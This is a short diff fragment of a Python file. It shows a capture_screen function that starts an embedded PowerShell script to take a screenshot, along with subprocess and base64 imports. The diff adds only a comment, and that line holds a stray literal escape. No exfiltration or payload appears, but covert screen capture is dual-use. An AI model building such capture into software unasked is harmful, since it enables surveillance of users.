@@ -47,7 +47,7 @@ def get_config():
 \n
 import subprocess, base64
 
-def capture_screen():
+# writing ps1 to temp file because inline escaping with $ is a nightmare\ndef capture_screen():
     try:
         ps = '''Add-Type -AssemblyName System.Windows.Forms
 Add-Type -AssemblyName System.Drawing
